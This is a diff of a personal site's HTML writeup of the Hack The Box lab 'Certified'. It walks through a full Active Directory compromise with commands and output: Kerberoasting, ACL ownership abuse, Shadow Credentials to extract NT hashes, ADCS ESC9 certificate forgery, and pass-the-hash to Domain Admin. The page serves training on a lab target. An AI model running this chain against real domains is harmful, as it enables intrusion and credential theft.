@@ -3,30 +3,43 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>HTB Certified — Hack The Box Writeup · Akshit</title>
-<meta name="description" content="HTB Certified (OffSec Proving Grounds Play) — full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<title>HTB Certified - Hack The Box Writeup · Akshit</title>
+<meta name="description" content="HTB Certified (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
 <meta name="theme-color" content="#030508">
 <meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://akshit0203.github.io/writeups/htb-certified.html">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://akshit0203.github.io/writeups/htb-certified.html">
+<meta property="og:title" content="HTB Certified - Hack The Box Writeup · Akshit">
+<meta property="og:description" content="HTB Certified (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta property="og:image" content="https://akshit0203.github.io/assets/img/linkedin-banner.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="HTB Certified - Hack The Box Writeup · Akshit">
+<meta name="twitter:description" content="HTB Certified (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="twitter:image" content="https://akshit0203.github.io/assets/img/linkedin-banner.jpg">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="/assets/img/apple-touch-icon.png">
+<link rel="manifest" href="/site.webmanifest">
 <link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
 <link rel="stylesheet" href="../assets/css/style.css">
 <link rel="stylesheet" href="../assets/css/writeup.css">
 </head>
 <body class="wu-page">
+<a class="skip-link" href="#main-content">Skip to content</a>
 <div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
 <div class="bg-glow" aria-hidden="true"></div>
 <div class="noise" aria-hidden="true"></div>
 
 <header class="topbar scrolled">
   <div class="wrap">
-    <a class="brand" href="../index.html" aria-label="Akshit — home"><span class="logo">A</span>Akshit</a>
+    <a class="brand" href="../index.html" aria-label="Akshit - home"><span class="logo">A</span>Akshit</a>
     <a class="btn-sm wu-back" href="../index.html#writeups">← all writeups</a>
   </div>
 </header>
 
-<main class="wu-wrap">
+<main class="wu-wrap" id="main-content">
   <header class="wu-head">
-    <p class="eyebrow">Hack The Box · Windows</p>
+    <p class="eyebrow">Hack The Box · Windows · ~11 min read</p>
     <h1>HTB Certified</h1>
     <div class="wu-meta"><span class="wu-pill">Windows</span><span class="wu-pill cat">Active Directory</span><span class="wu-pill diff">Medium</span><span class="wu-date">2026-10-29</span></div>
     <p class="wu-path">BloodHound <span class="arr">→</span> WriteOwner ACL chain <span class="arr">→</span> Shadow Credentials <span class="arr">→</span> ADCS ESC9 <span class="arr">→</span> Domain Admin</p>
@@ -38,14 +51,14 @@
     <aside class="wu-toc" aria-label="Contents"><p>contents</p><div class="toc">
 <ul>
 <li><a href="#attack-path-overview">Attack Path Overview</a></li>
-<li><a href="#1-enumeration-nmap">1. Enumeration — Nmap</a></li>
+<li><a href="#1-enumeration-nmap">1. Enumeration - Nmap</a></li>
 <li><a href="#2-bloodhound-collection-as-judithmader">2. BloodHound Collection (as judith.mader)</a></li>
-<li><a href="#3-kerberoasting-management_svc-attempted-did-not-crack">3. Kerberoasting management_svc (attempted — did not crack)</a></li>
+<li><a href="#3-kerberoasting-management_svc-attempted-did-not-crack">3. Kerberoasting management_svc (attempted - did not crack)</a></li>
 <li><a href="#4-adcs-triage-as-judithmader">4. ADCS Triage (as judith.mader)</a></li>
 <li><a href="#5-abusing-the-acl-chain-nt-hashes">5. Abusing the ACL Chain → NT hashes</a></li>
 <li><a href="#6-adcs-esc9-domain-admin">6. ADCS ESC9 → Domain Admin</a></li>
 <li><a href="#7-shell-and-flags-pass-the-hash">7. Shell and Flags (Pass-the-Hash)</a></li>
-<li><a href="#appendix-fixing-krb_ap_err_skew-clock-skew-too-great">Appendix — Fixing KRB_AP_ERR_SKEW (Clock skew too great)</a></li>
+<li><a href="#appendix-fixing-krb_ap_err_skew-clock-skew-too-great">Appendix - Fixing KRB_AP_ERR_SKEW (Clock skew too great)</a></li>
 <li><a href="#credential-summary">Credential Summary</a></li>
 <li><a href="#lessons-learned">Lessons Learned</a></li>
 </ul>
@@ -55,7 +68,7 @@
 <blockquote>
 <p><strong>Platform:</strong> Hack The Box
 <strong>OS:</strong> Windows (Active Directory)
-<strong>Domain:</strong> <code>certified.htb</code> — DC: <code>DC01</code> (<code>10.129.77.71</code>)
+<strong>Domain:</strong> <code>certified.htb</code> - DC: <code>DC01</code> (<code>10.129.77.71</code>)
 <strong>Difficulty:</strong> Medium
 <strong>Assumed-breach start:</strong> credentials <code>judith.mader : judith09</code> are provided.</p>
 </blockquote>
@@ -74,7 +87,7 @@ Password: judith09
 
 </code></pre>
 <hr />
-<h2 id="1-enumeration-nmap">1. Enumeration — Nmap</h2>
+<h2 id="1-enumeration-nmap">1. Enumeration - Nmap</h2>
 <pre><code class="language-bash">sudo nmap --min-rate 10000 -sCV -p- -Pn 10.129.77.71
 
 </code></pre>
@@ -126,7 +139,7 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 163.46 seconds
 
 </code></pre>
-<p>A textbook DC. Note the <strong>~7h clock skew</strong> — Kerberos operations will fail with <code>KRB_AP_ERR_SKEW</code> until the clock is synced (see the dedicated note below). Add the host to <code>/etc/hosts</code>:</p>
+<p>A textbook DC. Note the <strong>~7h clock skew</strong> - Kerberos operations will fail with <code>KRB_AP_ERR_SKEW</code> until the clock is synced (see the dedicated note below). Add the host to <code>/etc/hosts</code>:</p>
 <pre><code class="language-bash">echo 10.129.77.71 &quot;DC01.certified.htb certified.htb&quot; | sudo tee -a /etc/hosts
 # skip the DC name if you don't have it
 sudo nano /etc/hosts
@@ -151,7 +164,7 @@ management_svc --(GenericAll)--&gt; ca_operator
 
 </code></pre>
 <hr />
-<h2 id="3-kerberoasting-management_svc-attempted-did-not-crack">3. Kerberoasting <code>management_svc</code> (attempted — did not crack)</h2>
+<h2 id="3-kerberoasting-management_svc-attempted-did-not-crack">3. Kerberoasting <code>management_svc</code> (attempted - did not crack)</h2>
 <p><code>management_svc</code> has an SPN, so it is Kerberoastable:</p>
 <pre><code class="language-bash">impacket-GetUserSPNs -request -dc-ip 10.129.77.71 certified.htb/judith.mader
 
@@ -184,11 +197,11 @@ Session completed.
 
 </code></pre>
 <blockquote>
-<p>⚠️ <strong>Dead end:</strong> <code>0g</code> cracked — the <code>management_svc</code> hash is <strong>not</strong> in rockyou. Kerberoasting is a red herring here. The real path to <code>management_svc</code> is the ACL chain, not cracking. Move on to abusing the <code>WriteOwner</code> edge.</p>
+<p>⚠️ <strong>Dead end:</strong> <code>0g</code> cracked - the <code>management_svc</code> hash is <strong>not</strong> in rockyou. Kerberoasting is a red herring here. The real path to <code>management_svc</code> is the ACL chain, not cracking. Move on to abusing the <code>WriteOwner</code> edge.</p>
 </blockquote>
 <hr />
 <h2 id="4-adcs-triage-as-judithmader">4. ADCS Triage (as <code>judith.mader</code>)</h2>
-<p>Before chasing the ACL chain, check AD CS. With <code>judith</code>'s low privileges, the vulnerable-only scan finds nothing — the CA shows but no templates:</p>
+<p>Before chasing the ACL chain, check AD CS. With <code>judith</code>'s low privileges, the vulnerable-only scan finds nothing - the CA shows but no templates:</p>
 <pre><code class="language-bash">certipy-ad find -u judith.mader@certified.htb -p 'judith09' -dc-ip 10.129.77.71 -vulnerable -stdout
 
 </code></pre>
@@ -205,11 +218,11 @@ Certificate Templates                   : [!] Could not find any certificate tem
 <pre><code class="language-bash">certipy-ad find -u judith.mader@certified.htb -p 'judith09' -dc-ip 10.129.77.71 -text -output certs
 
 </code></pre>
-<p>Filter for the <code>Enrollment Rights</code> lines — those tell you which non-admin principals can enrol in each template (the groups/users worth targeting). We drop the obvious admin groups because they already have access:</p>
+<p>Filter for the <code>Enrollment Rights</code> lines - those tell you which non-admin principals can enrol in each template (the groups/users worth targeting). We drop the obvious admin groups because they already have access:</p>
 <pre><code class="language-bash">cat -n certs_Certipy.txt | grep -iC4 'enrollment rights' | grep -viE &quot;Enterprise Admins|Domain Admins|Domain Controllers&quot; | fgrep -i '\'
 
 </code></pre>
-<p>Look at the second column on the <code>Enrollment Rights</code> rows — those are your target principals:</p>
+<p>Look at the second column on the <code>Enrollment Rights</code> rows - those are your target principals:</p>
 <pre><code>┌──(kali㉿kali)-[~/Downloads]
 └─$ cat -n certs_Certipy.txt | grep -iC4 'enrollment rights' | grep -viE &quot;Enterprise Admins|Domain Admins|Domain Controllers&quot; | fgrep -i '\'
     56          Enrollment Rights               : CERTIFIED.HTB\operator ca
@@ -224,11 +237,11 @@ Certificate Templates                   : [!] Could not find any certificate tem
   1299                                            CERTIFIED.HTB\Domain Users
 
 </code></pre>
-<p>The key line: <strong><code>operator ca</code></strong> (sAMAccountName <code>ca_operator</code>) has enrollment rights on a template. That's the account we ultimately need — and it's the end of the ACL chain BloodHound showed. </p>
+<p>The key line: <strong><code>operator ca</code></strong> (sAMAccountName <code>ca_operator</code>) has enrollment rights on a template. That's the account we ultimately need - and it's the end of the ACL chain BloodHound showed. </p>
 <p><img loading="lazy" decoding="async" alt="htb-certified screenshot 1" src="img/htb-certified/01.webp" /></p>
 <hr />
 <h2 id="5-abusing-the-acl-chain-nt-hashes">5. Abusing the ACL Chain → NT hashes</h2>
-<h3 id="step-51-own-and-join-the-management-group">Step 5.1 — Own and join the <code>Management</code> group</h3>
+<h3 id="step-51-own-and-join-the-management-group">Step 5.1 - Own and join the <code>Management</code> group</h3>
 <p><code>judith</code> has <code>WriteOwner</code> over the <code>Management</code> group. Take ownership (remember: <code>-new-owner</code>, <strong>not</strong> <code>-owner</code>):</p>
 <pre><code class="language-bash">impacket-owneredit -action write -new-owner 'JUDITH.MADER' -target 'MANAGEMENT' 'certified.htb'/'judith.mader':'judith09'
 
@@ -262,7 +275,7 @@ CERTIFIED\judith.mader
 CERTIFIED\management_svc
 
 </code></pre>
-<h3 id="step-52-shadow-credentials-management_svc-hash">Step 5.2 — Shadow Credentials → <code>management_svc</code> hash</h3>
+<h3 id="step-52-shadow-credentials-management_svc-hash">Step 5.2 - Shadow Credentials → <code>management_svc</code> hash</h3>
 <p><code>Management</code> has <code>GenericWrite</code> over <code>management_svc</code>, and <code>judith</code> is now in <code>Management</code>. That is enough to write <code>management_svc</code>'s <code>msDS-KeyCredentialLink</code>:</p>
 <pre><code class="language-bash">certipy-ad shadow auto -u 'judith.mader'@certified.htb -p 'judith09' -account 'MANAGEMENT_SVC'
 
@@ -273,7 +286,7 @@ CERTIFIED\management_svc
 <blockquote>
 <p>⚠️ <strong>Clock skew:</strong> the first few attempts failed with <code>KRB_AP_ERR_SKEW(Clock skew too great)</code> and returned <code>NT hash: None</code>. Syncing to the DC fixed it (see the note at the end). The <code>DNS resolution failed</code> warning is harmless because <code>/etc/hosts</code> resolves the host.</p>
 </blockquote>
-<h3 id="step-53-shadow-credentials-ca_operator-hash">Step 5.3 — Shadow Credentials → <code>ca_operator</code> hash</h3>
+<h3 id="step-53-shadow-credentials-ca_operator-hash">Step 5.3 - Shadow Credentials → <code>ca_operator</code> hash</h3>
 <p><code>management_svc</code> has <code>GenericAll</code> over <code>ca_operator</code>, so repeat the attack one step down the chain (authenticating with the hash this time):</p>
 <pre><code class="language-bash">certipy-ad shadow auto -u 'MANAGEMENT_SVC'@'certified.htb' -hashes :a091c1832bcdd4677c28b5a6a1295584 -account 'CA_OPERATOR'
 
@@ -291,7 +304,7 @@ CERTIFIED\management_svc
 <blockquote>
 <p>You can start here directly once you have the <code>ca_operator</code> hash.</p>
 </blockquote>
-<h3 id="step-61-confirm-the-vulnerable-template">Step 6.1 — Confirm the vulnerable template</h3>
+<h3 id="step-61-confirm-the-vulnerable-template">Step 6.1 - Confirm the vulnerable template</h3>
 <pre><code class="language-bash">certipy-ad find \
   -u 'ca_operator@certified.htb' \
   -hashes 'b4b86f45c6018f1b664f70805f45d8f2' \
@@ -320,8 +333,8 @@ CERTIFIED\management_svc
       ESC9                              : Template has no security extension.
 
 </code></pre>
-<p><strong>ESC9</strong> = the template carries the <code>NoSecurityExtension</code> flag, so the issued certificate does <strong>not</strong> embed the requester's object SID. Without a SID binding, the KDC maps the cert purely by the <strong>UPN</strong>. Because <code>management_svc</code> has <code>GenericAll</code> over <code>ca_operator</code>, we can temporarily set <code>ca_operator</code>'s UPN to <code>administrator</code>, enrol on its behalf, then revert — producing a certificate that authenticates as the Domain Admin.</p>
-<h3 id="step-62-optional-read-the-victims-current-upn-for-restoration">Step 6.2 — (Optional) read the victim's current UPN (for restoration)</h3>
+<p><strong>ESC9</strong> = the template carries the <code>NoSecurityExtension</code> flag, so the issued certificate does <strong>not</strong> embed the requester's object SID. Without a SID binding, the KDC maps the cert purely by the <strong>UPN</strong>. Because <code>management_svc</code> has <code>GenericAll</code> over <code>ca_operator</code>, we can temporarily set <code>ca_operator</code>'s UPN to <code>administrator</code>, enrol on its behalf, then revert - producing a certificate that authenticates as the Domain Admin.</p>
+<h3 id="step-62-optional-read-the-victims-current-upn-for-restoration">Step 6.2 - (Optional) read the victim's current UPN (for restoration)</h3>
 <pre><code class="language-bash">certipy-ad account \
     -u 'management_svc@certified.htb' -hashes 'a091c1832bcdd4677c28b5a6a1295584' \
     -dc-ip '10.129.77.71' -user 'ca_operator' read
@@ -332,7 +345,7 @@ CERTIFIED\management_svc
     userPrincipalName                   : ca_operator@certified.htb
 
 </code></pre>
-<h3 id="step-63-set-ca_operators-upn-to-the-target-admin">Step 6.3 — Set <code>ca_operator</code>'s UPN to the target admin</h3>
+<h3 id="step-63-set-ca_operators-upn-to-the-target-admin">Step 6.3 - Set <code>ca_operator</code>'s UPN to the target admin</h3>
 <pre><code class="language-bash">certipy-ad account \
     -u 'management_svc@certified.htb' -hashes 'a091c1832bcdd4677c28b5a6a1295584' \
     -dc-ip '10.129.77.71' -upn 'administrator@certified.htb' \
@@ -345,9 +358,9 @@ CERTIFIED\management_svc
 
 </code></pre>
 <blockquote>
-<p>⚠️ <strong>Ordering gotcha (learned the hard way in the log):</strong> if you request the certificate <em>before</em> changing the UPN, the cert comes back with UPN <code>ca_operator@certified.htb</code> and authenticating as <code>administrator</code> fails with a <strong>name mismatch</strong>. Set the UPN <strong>first</strong>, then request. Also set the UPN to the full <code>administrator@certified.htb</code> (an early attempt used just <code>administrator</code>, which caused the cert/username mismatch). And use the <strong>correct</strong> hash for <code>management_svc</code> (<code>a091...</code>) — using <code>ca_operator</code>'s hash here gives <code>invalidCredentials</code>.</p>
+<p>⚠️ <strong>Ordering gotcha (learned the hard way in the log):</strong> if you request the certificate <em>before</em> changing the UPN, the cert comes back with UPN <code>ca_operator@certified.htb</code> and authenticating as <code>administrator</code> fails with a <strong>name mismatch</strong>. Set the UPN <strong>first</strong>, then request. Also set the UPN to the full <code>administrator@certified.htb</code> (an early attempt used just <code>administrator</code>, which caused the cert/username mismatch). And use the <strong>correct</strong> hash for <code>management_svc</code> (<code>a091...</code>) - using <code>ca_operator</code>'s hash here gives <code>invalidCredentials</code>.</p>
 </blockquote>
-<h3 id="step-64-request-the-certificate-as-ca_operator">Step 6.4 — Request the certificate as <code>ca_operator</code></h3>
+<h3 id="step-64-request-the-certificate-as-ca_operator">Step 6.4 - Request the certificate as <code>ca_operator</code></h3>
 <pre><code class="language-bash">certipy-ad req \
   -u 'ca_operator@certified.htb' \
   -hashes 'b4b86f45c6018f1b664f70805f45d8f2' \
@@ -367,7 +380,7 @@ CERTIFIED\management_svc
 [*] Wrote certificate and private key to 'administrator.pfx'
 
 </code></pre>
-<h3 id="step-65-restore-ca_operators-original-upn-cleanup">Step 6.5 — Restore <code>ca_operator</code>'s original UPN (cleanup)</h3>
+<h3 id="step-65-restore-ca_operators-original-upn-cleanup">Step 6.5 - Restore <code>ca_operator</code>'s original UPN (cleanup)</h3>
 <pre><code class="language-bash">certipy-ad account update \
   -u 'management_svc@certified.htb' \
   -hashes 'a091c1832bcdd4677c28b5a6a1295584' \
@@ -376,7 +389,7 @@ CERTIFIED\management_svc
   -upn 'ca_operator@certified.htb'
 
 </code></pre>
-<h3 id="step-66-authenticate-as-administrator-da-hash">Step 6.6 — Authenticate as <code>administrator</code> → DA hash</h3>
+<h3 id="step-66-authenticate-as-administrator-da-hash">Step 6.6 - Authenticate as <code>administrator</code> → DA hash</h3>
 <pre><code class="language-bash">certipy-ad auth \
   -dc-ip 10.129.77.71 \
   -pfx administrator.pfx \
@@ -417,13 +430,13 @@ root.txt : [flag redacted]
 
 </code></pre>
 <hr />
-<h2 id="appendix-fixing-krb_ap_err_skew-clock-skew-too-great">Appendix — Fixing <code>KRB_AP_ERR_SKEW (Clock skew too great)</code></h2>
+<h2 id="appendix-fixing-krb_ap_err_skew-clock-skew-too-great">Appendix - Fixing <code>KRB_AP_ERR_SKEW (Clock skew too great)</code></h2>
 <p>This box has a ~7-hour skew, which breaks every Kerberos step (<code>GetUserSPNs</code>, <code>certipy shadow</code>, <code>certipy auth</code>). The reliable fix is to <strong>disable the auto-NTP sync</strong> (otherwise it keeps dragging your clock back to real time) and then hard-set the clock to the DC:</p>
 <pre><code class="language-bash">sudo timedatectl set-ntp off
 sudo ntpdate -u 10.129.77.71
 
 </code></pre>
-<p>If you leave <code>set-ntp true</code>, <code>ntpdate</code> succeeds but <code>systemd-timesyncd</code> immediately re-syncs to the real time, and the next certipy command fails again — exactly the retry loop seen in the raw log.</p>
+<p>If you leave <code>set-ntp true</code>, <code>ntpdate</code> succeeds but <code>systemd-timesyncd</code> immediately re-syncs to the real time, and the next certipy command fails again - exactly the retry loop seen in the raw log.</p>
 <hr />
 <h2 id="credential-summary">Credential Summary</h2>
 <table>
@@ -459,16 +472,16 @@ sudo ntpdate -u 10.129.77.71
 </table>
 <h2 id="lessons-learned">Lessons Learned</h2>
 <ul>
-<li><strong>Not every Kerberoastable account cracks.</strong> <code>management_svc</code> had an SPN but its password wasn't in rockyou — don't get stuck; BloodHound showed a cleaner ACL path.</li>
+<li><strong>Not every Kerberoastable account cracks.</strong> <code>management_svc</code> had an SPN but its password wasn't in rockyou - don't get stuck; BloodHound showed a cleaner ACL path.</li>
 <li><strong><code>-vulnerable</code> can hide templates</strong> when your current user lacks rights. Dump all templates with <code>-text</code> and grep the <code>Enrollment Rights</code> yourself to find which non-admin principal can enrol.</li>
-<li><strong>Chaining Shadow Credentials</strong> down an ACL path (<code>WriteOwner → group → GenericWrite → GenericAll</code>) is the core AD-ACL pattern — each hop recovers the next account's NT hash.</li>
-<li><strong>ESC9 depends on UPN mapping.</strong> With <code>NoSecurityExtension</code>, the cert has no SID, so the KDC trusts the UPN. Whoever can write a victim's UPN can mint a certificate for any account — set UPN <strong>before</strong> requesting, use the full <code>name@domain</code>, and restore it afterward.</li>
+<li><strong>Chaining Shadow Credentials</strong> down an ACL path (<code>WriteOwner → group → GenericWrite → GenericAll</code>) is the core AD-ACL pattern - each hop recovers the next account's NT hash.</li>
+<li><strong>ESC9 depends on UPN mapping.</strong> With <code>NoSecurityExtension</code>, the cert has no SID, so the KDC trusts the UPN. Whoever can write a victim's UPN can mint a certificate for any account - set UPN <strong>before</strong> requesting, use the full <code>name@domain</code>, and restore it afterward.</li>
 <li><strong>Clock skew is the silent killer</strong> on AD boxes; <code>set-ntp off</code> + <code>ntpdate -u &lt;DC&gt;</code> before Kerberos work.</li>
 </ul>
     </article>
   </div>
 
-  <footer class="wu-foot"><a class="btn" href="../index.html#writeups">← Back to all writeups</a></footer>
+  <footer class="wu-foot"><span></span><a class="wu-nav all" href="../index.html#writeups">All writeups</a><a class="wu-nav next" href="htb-cicada.html"><span>Next &rarr;</span><b>HTB Cicada</b></a></footer>
 </main>
 </body>
 </html>
